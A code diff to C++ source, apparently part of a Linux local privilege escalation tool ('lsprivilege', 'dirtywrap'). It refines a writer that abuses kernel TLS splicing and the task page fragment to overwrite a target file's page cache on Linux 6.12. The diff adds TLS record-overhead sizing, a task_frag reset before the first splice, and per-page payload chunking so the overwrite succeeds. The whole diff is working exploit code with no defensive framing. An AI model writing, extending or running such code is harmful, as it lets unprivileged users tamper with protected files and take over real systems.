@@ -12,6 +12,15 @@
 namespace lsprivilege::session::backend::dirtywrap {
     namespace {
         constexpr std::size_t kFillerLength = 16;
+        /* The TLS 1.2 AES-GCM header, explicit IV, tag, and spliced filler
+         * must share one page with the spliced target range; larger chunks
+         * leave the page cache unmodified on Linux 6.12. */
+        constexpr std::uint64_t kTlsHeaderLength = 5;
+        constexpr std::uint64_t kTlsIvLength = 8;
+        constexpr std::uint64_t kTlsTagLength = 16;
+        constexpr std::uint64_t kRecordOverhead =
+                kTlsHeaderLength + kTlsIvLength + kTlsTagLength +
+                static_cast<std::uint64_t>(kFillerLength);
         constexpr std::size_t kVerifyBlockLength = 256;
         constexpr std::size_t kDrainBufferLength = 4096;
         constexpr std::array<std::byte, kFillerLength> kFillerBytes{};
@@ -227,6 +236,16 @@ namespace lsprivilege::session::backend::dirtywrap {
                     false};
         }
 
+        /* The kTLS TX scratch allocation and the AF_UNIX filler splice share
+         * current->task_frag. The record only overwrites the target page
+         * cache when that frag starts at compound-page offset zero, so roll
+         * over any cached page (possibly still pinned by an in-flight record)
+         * before the first TLS splice. */
+        if (platform::reset_task_page_frag(page_size_) != 0) {
+            return {WriteOutcome::CleanFailure, WriterStep::FragExhaust,
+                    current_errno_or(EIO), false, false};
+        }
+
         const std::int64_t target_to_tls = platform::splice_bytes(
             pipe_read.get(), nullptr, tls_fd_, nullptr, length, true);
         if (target_to_tls != requested) {
@@ -357,16 +376,25 @@ namespace lsprivilege::session::backend::dirtywrap {
                     WriterStep::InvalidRequest, EOVERFLOW};
         }
 
-        const std::uint64_t first_capacity =
-                page_size_ - (request.file_offset % page_size_);
-        const std::uint64_t first_chunk = std::min(first_capacity, total);
-        const std::uint64_t after_first = total - first_chunk;
-        const std::uint64_t chunk_count =
-                1 + (after_first / page_size_) +
-                ((after_first % page_size_) != 0 ? 1 : 0);
-        if (chunk_count > static_cast<std::uint64_t>(attempt_budget)) {
-            return {WriteOutcome::CleanFailure, 0, 0,
-                    WriterStep::AttemptBudgetExhausted, 0};
+        const std::uint64_t max_chunk =
+                page_size_ > kRecordOverhead ? page_size_ - kRecordOverhead
+                                             : 1;
+        const auto chunk_capacity = [this, max_chunk](
+                std::uint64_t position) noexcept {
+            const std::uint64_t page_remaining =
+                    page_size_ - (position % page_size_);
+            return std::min(page_remaining, max_chunk);
+        };
+        std::uint64_t chunk_count = 0;
+        const std::uint64_t end = request.file_offset + total;
+        for (std::uint64_t position = request.file_offset; position < end;) {
+            if (chunk_count >=
+                static_cast<std::uint64_t>(attempt_budget)) {
+                return {WriteOutcome::CleanFailure, 0, 0,
+                        WriterStep::AttemptBudgetExhausted, 0};
+            }
+            ++chunk_count;
+            position += chunk_capacity(position);
         }
 
         std::size_t processed = 0;
@@ -375,13 +403,11 @@ namespace lsprivilege::session::backend::dirtywrap {
             const std::uint64_t offset =
                     request.file_offset +
                     static_cast<std::uint64_t>(processed);
-            const std::uint64_t page_remaining =
-                    page_size_ - (offset % page_size_);
             const std::uint64_t remaining =
                     static_cast<std::uint64_t>(
                         request.payload.size() - processed);
             const std::size_t chunk_length = static_cast<std::size_t>(
-                std::min(page_remaining, remaining));
+                std::min(chunk_capacity(offset), remaining));
             const std::span<const std::byte> chunk =
                     request.payload.subspan(processed, chunk_length);
 
